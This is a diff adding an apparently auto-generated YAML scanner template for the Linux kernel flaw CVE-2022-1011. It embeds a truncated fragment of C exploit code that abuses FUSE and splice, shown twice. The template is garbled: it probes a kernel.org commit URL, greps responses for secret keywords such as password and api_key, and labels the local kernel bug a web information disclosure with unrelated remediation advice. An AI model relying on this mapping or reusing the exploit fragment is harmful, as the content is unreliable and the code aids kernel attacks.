@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-5666'
+Name: 'Linux kernel 资源管理错误漏洞（CVE-2022-1011）'
+CVEId: 'CVE-2022-1011'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/pub/scm/linux/kernel/git/torvalds/linux.git/commit?id=0c4bcfdecb1ac0967619ee7ff44871d93c08c909%3Cbr%3E'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Linux kernel 资源管理错误漏洞（CVE-2022-1011）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE-2022-1011%3C/h1%3E
+  %3Cp%3E修复链接：https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit?id=0c4bcfdecb1ac0967619ee7ff44871d93c08c909%3Cbr%3E
+  该漏洞主要是由于漏洞的主要只由于splice的异步的特性，导致可以在用户文件系统进程中（服务端）保留服务请求的进程（客户端）的一段内存。文件系统进程在write关闭后仍然保持着对write源内存页的引用（文件系统进程只有读的权限，个人感觉危害不大:(）。%3Cbr%3E
+  核心的逻辑如下，当客户端的page放入pipe之后，先向客户端回复fuse的write请求让write结束，这时pipe中仍然保留write的src的page的引用，再write结束之后再读取src的内容。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Evoid fuse_do_write(fd)
+  {
+   fflush(stdout);
+   puts("-----------------------");
+   puts("[+] start do_write");
+   // splice read requset from pipe
+   puts("[+] create pipe");
+   int pfd[2], ret;
+   ret = pipe(pfd);
+   if (ret < 0)
+   fatal("pipe");
+   size_t bufsize = getpagesize() + 0x1000;
+   ret = splice(fd, NULL, pfd[1], NULL, bufsize, 0);
+   if (ret < 0)
+   fatal("splice");
+   // 通过splice读取头部；
+   struct fuse_in_header in;
+   ret = read(pfd[0], &in, sizeof(struct fuse_in_header));
+   if (ret < 0)
+   fatal("read head");
+   fuse_show_req_head(&in);
+   puts("[+] send reply finish write");//回复write请求
+   struct fuse_write_out outarg;
+   outarg.size = 1;
+   outarg.padding = 0;
+   printf("unique: %d\n", in.unique);
+   fuse_send_reply(fd, &outarg, sizeof(outarg), 0, in.unique);
+   // 阻塞
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-9882）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109882
+  https://github.com/xkaneiki/CVE-2022-1011-POC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Linux kernel 资源管理错误漏洞（CVE-2022-1011）
+    Description: |
+      【语料描述】Linux kernel 资源管理错误漏洞（CVE-2022-1011）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE-2022-1011%3C/h1%3E
+      %3Cp%3E修复链接：https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit?id=0c4bcfdecb1ac0967619ee7ff44871d93c08c909%3Cbr%3E
+      该漏洞主要是由于漏洞的主要只由于splice的异步的特性，导致可以在用户文件系统进程中（服务端）保留服务请求的进程（客户端）的一段内存。文件系统进程在write关闭后仍然保持着对write源内存页的引用（文件系统进程只有读的权限，个人感觉危害不大:(）。%3Cbr%3E
+      核心的逻辑如下，当客户端的page放入pipe之后，先向客户端回复fuse的write请求让write结束，这时pipe中仍然保留write的src的page的引用，再write结束之后再读取src的内容。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Evoid fuse_do_write(fd)
+      {
+       fflush(stdout);
+       puts("-----------------------");
+       puts("[+] start do_write");
+       // splice read requset from pipe
+       puts("[+] create pipe");
+       int pfd[2], ret;
+       ret = pipe(pfd);
+       if (ret < 0)
+       fatal("pipe");
+       size_t bufsize = getpagesize() + 0x1000;
+       ret = splice(fd, NULL, pfd[1], NULL, bufsize, 0);
+       if (ret < 0)
+       fatal("splice");
+       // 通过splice读取头部；
+       struct fuse_in_header in;
+       ret = read(pfd[0], &in, sizeof(struct fuse_in_header));
+       if (ret < 0)
+       fatal("read head");
+       fuse_show_req_head(&in);
+       puts("[+] send reply finish write");//回复write请求
+       struct fuse_write_out outarg;
+       outarg.size = 1;
+       outarg.padding = 0;
+       printf("unique: %d\n", in.unique);
+       fuse_send_reply(fd, &outarg, sizeof(outarg), 0, in.unique);
+       // 阻塞
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-9882）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-9882)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-9882). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
